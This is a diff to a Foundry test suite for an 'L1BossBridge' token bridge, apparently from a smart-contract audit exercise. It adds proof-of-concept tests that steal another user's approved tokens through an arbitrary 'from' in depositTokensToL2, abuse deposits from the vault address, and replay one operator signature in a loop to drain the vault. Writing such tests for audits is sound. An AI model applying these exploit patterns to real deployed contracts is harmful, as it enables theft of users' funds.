@@ -2,12 +2,12 @@
 pragma solidity 0.8.20;
 
 import { Test, console2 } from "forge-std/Test.sol";
-import { ECDSA } from "openzeppelin/contracts/utils/cryptography/ECDSA.sol";
-import { MessageHashUtils } from "openzeppelin/contracts/utils/cryptography/MessageHashUtils.sol";
-import { Ownable } from "openzeppelin/contracts/access/Ownable.sol";
+import { ECDSA } from "@openzeppelin/contracts/utils/cryptography/ECDSA.sol";
+import { MessageHashUtils } from "@openzeppelin/contracts/utils/cryptography/MessageHashUtils.sol";
+import { Ownable } from "@openzeppelin/contracts/access/Ownable.sol";
 import { Pausable } from "@openzeppelin/contracts/utils/Pausable.sol";
 import { L1BossBridge, L1Vault } from "../src/L1BossBridge.sol";
-import { IERC20 } from "openzeppelin/contracts/interfaces/IERC20.sol";
+import { IERC20 } from "@openzeppelin/contracts/interfaces/IERC20.sol";
 import { L1Token } from "../src/L1Token.sol";
 
 contract L1BossBridgeTest is Test {
@@ -222,5 +222,86 @@ contract L1BossBridgeTest is Test {
         returns (uint8 v, bytes32 r, bytes32 s)
     {
         return vm.sign(privateKey, MessageHashUtils.toEthSignedMessageHash(keccak256(message)));
+    }
+
+    function testStealMoneyFromOtherUsers() public {
+        // alice
+        vm.prank(user);
+        token.approve(address(tokenBridge), type(uint256).max);
+
+        // attacker setup
+        uint256 depositAmount = token.balanceOf(user);
+        address attacker = makeAddr("attacker");
+
+        vm.startPrank(attacker);
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(user, attacker, depositAmount);
+        tokenBridge.depositTokensToL2(user, attacker, depositAmount);
+
+        assertEq(token.balanceOf(address(user)), 0);
+        assertEq(token.balanceOf(address(vault)), depositAmount);
+        vm.stopPrank();
+    }
+
+    function testStealMoneyFromTheVault() public {
+        // alice
+        vm.prank(user);
+        token.approve(address(tokenBridge), type(uint256).max);
+
+        // bob
+        uint256 depositAmount = token.balanceOf(user);
+        address attacker = makeAddr("attacker");
+
+        vm.startPrank(attacker);
+        vm.expectEmit(address(tokenBridge));
+        emit Deposit(user, attacker, depositAmount);
+        tokenBridge.depositTokensToL2(user, attacker, depositAmount);
+        tokenBridge.depositTokensToL2(address(vault), attacker, depositAmount);
+        tokenBridge.depositTokensToL2(address(vault), attacker, depositAmount);
+        tokenBridge.depositTokensToL2(address(vault), attacker, depositAmount);
+        tokenBridge.depositTokensToL2(address(vault), attacker, depositAmount);
+
+        assertEq(token.balanceOf(address(vault)), depositAmount);
+        vm.stopPrank();
+    }
+    
+    function testSignatureReplay() public {
+        uint256 vaultInitialBalance = 1000e18;
+        uint256 attackerInitialBalance = 100e18;
+        // assume the vault already holds some token
+        deal(address(token), address(vault), vaultInitialBalance);
+        address attacker = makeAddr("attacker");
+        deal(address(token), address(attacker), attackerInitialBalance);
+
+        // An attacker deposits some tokens into the vault
+        uint256 depositAmount = attackerInitialBalance;
+        vm.startPrank(attacker);
+        token.approve(address(tokenBridge), depositAmount);
+        tokenBridge.depositTokensToL2(attacker, attacker, depositAmount);
+        
+        // How to get message? 
+        bytes memory message = abi.encode(
+            address(token), // target
+            0, // value
+            abi.encodeCall(IERC20.transferFrom, 
+                (address(vault), 
+                attacker, 
+                depositAmount)
+            ) // data
+        );
+
+        (uint8 v, bytes32 r, bytes32 s) = 
+            vm.sign(operator.key, 
+            MessageHashUtils.toEthSignedMessageHash(keccak256(message))
+        );
+
+        // replay
+        while (token.balanceOf(address(vault)) > 0) {
+            tokenBridge.withdrawTokensToL1(attacker, depositAmount, v, r, s);
+        }
+        vm.stopPrank();
+
+        assertEq(token.balanceOf(address(vault)), 0);
+        assertEq(token.balanceOf(address(attacker)), vaultInitialBalance + attackerInitialBalance);
     }
 }
